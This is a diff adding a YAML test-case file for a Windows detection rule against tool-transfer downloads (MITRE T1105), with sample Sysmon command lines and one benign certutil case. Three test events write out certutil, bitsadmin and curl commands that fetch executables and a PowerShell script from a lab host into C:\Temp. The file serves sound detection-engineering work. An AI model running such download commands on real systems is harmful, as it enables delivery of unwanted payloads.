@@ -1,0 +1,38 @@
+rule_id: 100701
+name: Tool download with certutil / curl / wget / bitsadmin
+technique: T1105
+tactic: Command and Control
+platform: windows
+split: dev
+log_source: Microsoft-Windows-Sysmon/Operational (EID 1)
+attack_script: attacks/windows/T1105-tool-transfer.ps1
+rule_file: rules/c2_collection_impact.xml
+status: drafted
+
+test_cases:
+  - name: certutil urlcache download
+    expect_match: true
+    expect_rule_id: 100701
+    expect_level: 10
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\certutil.exe'
+      win.eventdata.commandLine: 'certutil.exe -urlcache -split -f http://192.168.56.99/tool.exe C:\Temp\tool.exe'
+  - name: bitsadmin /transfer
+    expect_match: true
+    expect_rule_id: 100701
+    expect_level: 10
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\bitsadmin.exe'
+      win.eventdata.commandLine: 'bitsadmin /transfer labjob /download /priority normal http://192.168.56.99/a.ps1 C:\Temp\a.ps1'
+  - name: curl.exe downloading payload
+    expect_match: true
+    expect_rule_id: 100701
+    expect_level: 10
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\curl.exe'
+      win.eventdata.commandLine: 'curl.exe -s http://192.168.56.99/p.exe -o C:\Temp\p.exe'
+  - name: certutil verify cert (benign)
+    expect_match: false
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\certutil.exe'
+      win.eventdata.commandLine: 'certutil.exe -verify C:\Temp\cert.cer'
